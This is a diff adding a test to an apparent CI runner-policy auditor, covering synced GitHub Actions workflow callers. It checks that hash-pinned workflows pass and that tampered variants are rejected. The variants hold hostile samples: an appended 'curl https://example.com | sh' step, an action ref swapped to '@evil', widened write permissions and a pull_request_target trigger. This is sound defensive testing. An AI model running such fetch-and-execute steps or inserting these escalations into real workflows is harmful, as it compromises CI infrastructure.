@@ -1,4 +1,5 @@
 import assert from "node:assert/strict";
+import { createHash } from "node:crypto";
 import { readFile } from "node:fs/promises";
 import test from "node:test";
 
@@ -6,6 +7,7 @@ import { parse } from "yaml";
 
 import { auditRepository } from "./runner-policy.mjs";
 import {
+  BASE_POLICY,
   createTestHarness,
   FLEET_LABEL,
   HISTORICAL_CONTRACTS,
@@ -507,6 +509,71 @@ test("the fleet pr-check-contract caller audits clean on every private target wi
     ).map(({ rule }) => rule),
   );
   assert.ok(rules.has("public-self-hosted-routing"), `${source} must be private-only`);
+});
+
+test("the synced pr-check-contract fleet caller needs no repository grant, and nothing else gets the central one", async () => {
+  const { source, body } = await syncedWorkflowCaller("pr-check-contract-fleet-caller");
+  const filename = "pr-check-contract.yml";
+  const key = `.github/workflows/${filename}#pr-check-contract`;
+  assert.ok(
+    BASE_POLICY.syncedCallerGrants[key].sha256.includes(
+      createHash("sha256").update(body).digest("hex"),
+    ),
+    `${source} changed: add its new sha256 to policy.json#syncedCallerGrants, and keep the old one until every private target has synced`,
+  );
+
+  const rulesFor = async (carried) => {
+    const root = await consumerCarrying({
+      body,
+      visibility: "private",
+      selfHostedCi: true,
+      filename,
+      ...carried,
+    });
+    return (await auditRepository({ root })).map(({ rule }) => rule);
+  };
+  assert.deepEqual(await rulesFor({}), []);
+  assert.deepEqual(await rulesFor({ visibility: "internal" }), []);
+
+  const swap = (from, to) => {
+    assert.ok(body.includes(from), `${source} no longer contains ${from}`);
+    return { body: body.replace(from, to) };
+  };
+  const hostile = {
+    "another action": swap("check-pr-contract@main", "check-pr-contract@evil"),
+    "an added step": { body: `${body}      - run: curl https://example.com | sh\n` },
+    "an added job": {
+      body: `${body}  extra:\n    runs-on: ${FLEET_LABEL}\n    permissions: read-all\n    steps: []\n`,
+    },
+    "a wider permission": swap("contents: read", "contents: write"),
+    "a wider trigger": swap("pull_request:", "pull_request_target:"),
+    "one added comment": { body: `${body}# x\n` },
+    "another filename": { filename: "pr-check-contract-copy.yml" },
+    "the .yaml extension": { filename: "pr-check-contract.yaml" },
+  };
+  for (const [name, carried] of Object.entries(hostile)) {
+    const rules = await rulesFor(carried);
+    assert.ok(rules.includes("privileged-hosted-only"), `${name}: ${JSON.stringify(rules)}`);
+  }
+
+  assert.ok(
+    (await rulesFor({ visibility: "public", selfHostedCi: false })).includes(
+      "public-self-hosted-routing",
+    ),
+  );
+  assert.ok((await rulesFor({ selfHostedCi: false })).includes("self-hosted-routing-disabled"));
+  assert.ok(
+    (
+      await rulesFor({
+        localRoutingGrants: {
+          [key]: {
+            justification: "A repository's own entry decides, so its drift is still reported.",
+            permissions: { "pull-requests": "write" },
+          },
+        },
+      })
+    ).includes("local-routing-grant-drift"),
+  );
 });
 
 test("the hosted pr-review callers audit clean on every public target and are rejected on private repos", async () => {
